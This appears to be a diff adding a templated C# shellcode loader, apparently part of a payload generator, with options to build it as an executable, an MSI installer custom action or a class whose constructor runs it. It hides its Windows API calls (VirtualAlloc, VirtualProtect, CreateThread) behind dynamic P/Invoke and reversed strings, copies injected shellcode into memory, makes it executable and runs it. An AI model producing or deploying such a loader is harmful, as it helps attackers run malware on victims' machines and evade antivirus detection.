@@ -1,0 +1,102 @@
+using System;
+using System.Reflection;
+using System.Reflection.Emit;
+using System.Runtime.InteropServices;
+{% if msi_mode %}
+using Microsoft.Deployment.WindowsInstaller;
+{% endif %}
+
+namespace {{ namespace }}
+{
+    public class {{ classname }}
+    {
+        private static string obf_r(string s) { char[] c = s.ToCharArray(); Array.Reverse(c); return new string(c); }
+
+        public static object obf_DynPInvoke(Type type, string library, string method, Object[] args, Type[] paramTypes) {
+            AssemblyName asmName = new AssemblyName("A");
+            AssemblyBuilder asmBuilder = AppDomain.CurrentDomain.DefineDynamicAssembly(asmName, AssemblyBuilderAccess.Run);
+            ModuleBuilder modBuilder = asmBuilder.DefineDynamicModule("B");
+            MethodBuilder methBuilder = modBuilder.DefinePInvokeMethod(
+                method, library,
+                MethodAttributes.Public | MethodAttributes.Static | MethodAttributes.PinvokeImpl,
+                CallingConventions.Standard, type, paramTypes,
+                CallingConvention.Winapi, CharSet.Ansi
+            );
+            methBuilder.SetImplementationFlags(methBuilder.GetMethodImplementationFlags() | MethodImplAttributes.PreserveSig);
+            modBuilder.CreateGlobalFunctions();
+            MethodInfo dynMethod = modBuilder.GetMethod(method);
+            return dynMethod.Invoke(null, args);
+        }
+
+        private static IntPtr obf_VirtualAlloc(IntPtr lpAddress, UInt32 dwSize, UInt32 flAllocationType, UInt32 flProtect) {
+            Type[] paramTypes = { typeof(IntPtr), typeof(UInt32), typeof(UInt32), typeof(UInt32) };
+            Object[] args = { lpAddress, dwSize, flAllocationType, flProtect };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("collAlautriV"), args, paramTypes);
+        }
+
+        private static IntPtr obf_CreateThread(UInt32 lpThreadAttributes, UInt32 dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, UInt32 dwCreationFlags, ref UInt32 lpThreadId) {
+            Type[] paramTypes = { typeof(UInt32), typeof(UInt32), typeof(IntPtr), typeof(IntPtr), typeof(UInt32), typeof(UInt32).MakeByRefType() };
+            Object[] args = { lpThreadAttributes, dwStackSize, lpStartAddress, lpParameter, dwCreationFlags, lpThreadId };
+            return (IntPtr)obf_DynPInvoke(typeof(IntPtr), obf_r("lld.23lenrek"), obf_r("daerhTetaerC"), args, paramTypes);
+        }
+
+        private static UInt32 obf_WaitForSingleObject(IntPtr hHandle, UInt32 dwMilliseconds) {
+            Type[] paramTypes = { typeof(IntPtr), typeof(UInt32) };
+            Object[] args = { hHandle, dwMilliseconds };
+            return (UInt32)(Int32)obf_DynPInvoke(typeof(Int32), obf_r("lld.23lenrek"), obf_r("tcejbOelgniSroFtiaW"), args, paramTypes);
+        }
+
+        private static Int32 obf_VirtualProtect(IntPtr lpAddress, UInt32 dwSize, UInt32 flNewProtect, ref UInt32 lpflOldProtect) {
+            Type[] paramTypes = { typeof(IntPtr), typeof(UInt32), typeof(UInt32), typeof(UInt32).MakeByRefType() };
+            Object[] args = { lpAddress, dwSize, flNewProtect, lpflOldProtect };
+            return (Int32)obf_DynPInvoke(typeof(Int32), obf_r("lld.23lenrek"), obf_r("tcetorPlautriV"), args, paramTypes);
+        }
+
+        private static void obf_Sleep(UInt32 dwMilliseconds) {
+            Type[] paramTypes = { typeof(UInt32) };
+            Object[] args = { dwMilliseconds };
+            obf_DynPInvoke(typeof(void), obf_r("lld.23lenrek"), obf_r("peelS"), args, paramTypes);
+        }
+
+        private static byte[] shellcode = new byte[] { {{ shellcode_bytes }} };
+
+        public static bool Execute()
+        {
+            IntPtr addr = obf_VirtualAlloc(IntPtr.Zero, (uint)shellcode.Length, 0x1000, 0x04);
+            Marshal.Copy(shellcode, 0, addr, shellcode.Length);
+            uint oldProtect = 0;
+            obf_VirtualProtect(addr, (uint)shellcode.Length, 0x20, ref oldProtect);
+            uint threadId = 0;
+            IntPtr hThread = obf_CreateThread(0, 0, addr, IntPtr.Zero, 0, ref threadId);
+            obf_WaitForSingleObject(hThread, 0xFFFFFFFF);
+            return true;
+        }
+
+{% if msi_mode %}
+        [CustomAction]
+        public static ActionResult {{ method }}(Session session)
+        {
+            IntPtr addr = obf_VirtualAlloc(IntPtr.Zero, (uint)shellcode.Length, 0x1000, 0x04);
+            Marshal.Copy(shellcode, 0, addr, shellcode.Length);
+            uint oldProtect = 0;
+            obf_VirtualProtect(addr, (uint)shellcode.Length, 0x20, ref oldProtect);
+            uint threadId = 0;
+            obf_CreateThread(0, 0, addr, IntPtr.Zero, 0, ref threadId);
+            obf_Sleep(5000);
+            return ActionResult.Success;
+        }
+{% else %}
+        public {{ classname }}()
+        {
+            Execute();
+        }
+{% endif %}
+
+{% if exe_mode %}
+        static void Main(string[] args)
+        {
+            Execute();
+        }
+{% endif %}
+    }
+}
